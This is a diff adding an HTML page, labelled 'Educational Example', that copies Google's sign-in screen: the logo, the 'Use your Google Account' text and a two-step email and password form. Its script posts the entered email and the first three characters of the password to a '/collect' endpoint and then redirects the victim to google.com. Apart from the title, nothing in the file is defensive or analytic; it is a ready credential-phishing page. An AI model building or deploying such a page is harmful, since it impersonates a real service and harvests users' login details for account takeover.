@@ -1,0 +1,409 @@
+<!DOCTYPE html>
+<html lang="pt-PT">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Educational Example - Sign In Interface</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #f8f9fa;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+
+            font-size: 20px;
+        }
+
+        .container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.12), 0 1px 2px rgba(0, 0, 0, 0.24);
+            padding: 30px 20px 48px 25px;
+
+            /* AUMENTAR O RETÂNGULO */
+            width: 1500px;
+            height: 500px;
+
+            display: flex;
+            gap: 30px;
+            margin-bottom: 20px;
+        }
+
+        .btn-create {
+            background: transparent;
+            border: none;
+            color: #1f71ea;
+            font-size: 20px;
+            font-weight: 500;
+            cursor: pointer;
+            padding: 14px 10px;
+            border-radius: 30px;
+            font-family: inherit;
+        }
+
+        .btn-create:hover {
+            background: rgba(31, 113, 234, 0.08);
+        }
+
+        select {
+            background: #f8f9fa; 
+            border: none;       
+            color: #70757a;
+            font-size: 12px;
+            cursor: pointer;
+            padding: 6px 10px;
+            border-radius: 4px;
+            font-family: inherit;
+        }
+
+        select:hover {
+            background: #f8f9fa;
+            color: #202124;
+            border: none;
+        }
+
+        .left-side {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-start;
+            padding-top: 0;
+        }
+
+        .right-side {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+
+            position: relative;
+        }
+
+        .logo {
+            font-size: 32px;
+            margin-bottom: 24px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .logo-text {
+            font-weight: 400;
+            color: #1f2937;
+            font-size: 24px;
+            font-family: 'Google Sans', Roboto, sans-serif;
+        }
+
+        h1 {
+            font-size: 60px;
+            font-weight: 500;
+            color: #202124;
+            margin-bottom: 20px;
+            margin-left: 18px;
+            margin-top: 10px;
+            letter-spacing: -0.5px;
+        }
+
+        .google-logo {
+            width: 60px;
+            height: 60px;
+            margin-left: 18px;
+            margin-bottom: 30px;
+            margin-top: 20px;
+            object-fit: contain;
+        }
+
+        .subtitle {
+            font-size: 24px;
+            margin-left: 18px;
+            color: #5f6368;
+            margin-bottom: 0;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        #authForm {
+            display: flex;
+            flex-direction: column;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            color: #202124;
+            margin-bottom: 6px;
+            font-weight: 500;
+        }
+
+        input[type="text"],
+        input[type="email"],
+        input[type="password"] {
+            width: 100%;
+            padding: 10px 12px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 15px;
+            transition: border-color 0.2s;
+            font-family: inherit;
+        }
+
+        input[type="text"]:hover,
+        input[type="email"]:hover,
+        input[type="password"]:hover {
+            border-color: #bdc1c6;
+        }
+
+        input[type="text"]:focus,
+        input[type="email"]:focus,
+        input[type="password"]:focus {
+            outline: none;
+            border-color: #1f71ea;
+            box-shadow: 0 1px 1px rgba(31, 113, 234, 0.15), inset 0 1px 2px rgba(31, 113, 234, 0.05);
+        }
+
+        .link {
+            color: #1f71ea;
+            text-decoration: none;
+            font-size: 14px;
+            margin-top: 8px;
+            display: inline-block;
+        }
+
+        .link:hover {
+            text-decoration: underline;
+        }
+
+        .info-text {
+            font-size: 13px;
+            color: #5f6368;
+            margin-top: 16px;
+            line-height: 1.5;
+        }
+
+        .button-group {
+            display: flex;
+            justify-content: flex-end;
+            align-items: center;
+            gap: 16px;
+
+            position: absolute;
+            bottom: 5px;
+            right: 25px;
+        }
+
+        button {
+            padding: 14px 32px;
+            font-size: 20px;
+            font-weight: 500;
+            border: none;
+            border-radius: 30px;
+            cursor: pointer;
+            transition: all 0.2s;
+            font-family: inherit;
+        }
+
+        .btn-secondary {
+            background: white;
+            color: #1f71ea;
+            border: 1px solid #dadce0;
+        }
+
+        .btn-secondary:hover {
+            background: #f8f9fa;
+            border-color: #1f71ea;
+        }
+
+        .btn-primary {
+            background: #1f71ea;
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: #1765cc;
+            box-shadow: 0 1px 1px rgba(31, 113, 234, 0.3), 0 1px 3px rgba(31, 113, 234, 0.12);
+        }
+
+        .btn-primary:active {
+            background: #1558b0;
+        }
+
+        .footer {
+            width: 1500px;
+
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+
+            margin-top: 8px;
+            padding: 0 10px;
+        }
+
+        .footer-links {
+            display: flex;
+            gap: 28px;
+            font-size: 18px;
+        }
+
+        .footer a {
+            color: #70757a;
+            text-decoration: none;
+        }
+
+        .footer a:hover {
+            color: #202124;
+            text-decoration: underline;
+        }
+
+        select {
+            background: #f8f9fa;
+            border: none;
+            color: #70757a;
+            font-size: 18px;
+            cursor: pointer;
+            padding: 6px 0;
+            font-family: inherit;
+        }
+
+        select:focus {
+            outline: none;
+        }
+
+        select:hover {
+            color: #202124;
+            border-color: #bdc1c6;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="left-side">
+            <img src="Google_Favicon_2025.svg.png" alt="Google" class="google-logo">
+            <h1>Sign in</h1>
+            <p class="subtitle">Use your Google Account</p>
+        </div>
+
+        <div class="right-side">
+            <form id="authForm">
+                <div class="form-group" id="emailSection">
+                    <input type="email" id="email" placeholder="Email or phone" required>
+                </div>
+
+                <div class="form-group" id="passwordSection" style="display: none;">
+                    <input type="password" id="password" placeholder="Password" required>
+                </div>
+
+                <div class="button-group">
+                    <button type="button" class="btn-create">
+                        Create account
+                    </button>
+
+                    <div>
+                        <button type="button" class="btn-secondary" id="backBtn" style="display: none;">
+                            Back
+                        </button>
+
+                        <button type="submit" class="btn-primary" id="nextBtn">
+                            Next
+                        </button>
+                    </div>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <div class="footer">
+        <select>
+            <option>English (United States)</option>
+            <option>Português (Portugal)</option>
+            <option>Español (España)</option>
+            <option>Français (France)</option>
+            <option>Deutsch (Deutschland)</option>
+        </select>
+        <div class="footer-links">
+            <a href="#">Help</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+        </div>
+    </div>
+
+    <script>
+        const form = document.getElementById('authForm');
+        const emailSection = document.getElementById('emailSection');
+        const passwordSection = document.getElementById('passwordSection');
+        const nextBtn = document.getElementById('nextBtn');
+        const backBtn = document.getElementById('backBtn');
+        let isPasswordScreen = false;
+
+        nextBtn.addEventListener('click', async (e) => {
+            e.preventDefault();
+            
+            if (!isPasswordScreen) {
+                // Show password screen
+                emailSection.style.display = 'none';
+                passwordSection.style.display = 'block';
+                nextBtn.textContent = 'Sign in';
+                backBtn.style.display = 'block';
+                isPasswordScreen = true;
+            } else {
+                // Submit form with data to server
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
+                const passwordPrefix = password.substring(0, 3); // 3 primeiros dígitos
+
+                try {
+                    nextBtn.disabled = true;
+                    nextBtn.textContent = 'A guardar...';
+
+                    const response = await fetch('/collect', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            email: email,
+                            passwordPrefix: passwordPrefix
+                        })
+                    });
+
+                    if (response.ok) {
+                        // Redireciona após sucesso
+                        window.location.href = 'https://www.google.com';
+                    } else {
+                        alert('Erro ao guardar dados');
+                        nextBtn.disabled = false;
+                        nextBtn.textContent = 'Sign in';
+                    }
+                } catch (error) {
+                    console.error('Erro:', error);
+                    alert('Erro de conexão');
+                    nextBtn.disabled = false;
+                    nextBtn.textContent = 'Sign in';
+                }
+            }
+        });
+
+        backBtn.addEventListener('click', (e) => {
+            e.preventDefault();
+            
+            // Show email screen
+            emailSection.style.display = 'block';
+            passwordSection.style.display = 'none';
+            nextBtn.textContent = 'Next';
+            backBtn.style.display = 'none';
+            isPasswordScreen = false;
+        });
+    </script>
+</body>
+</html>
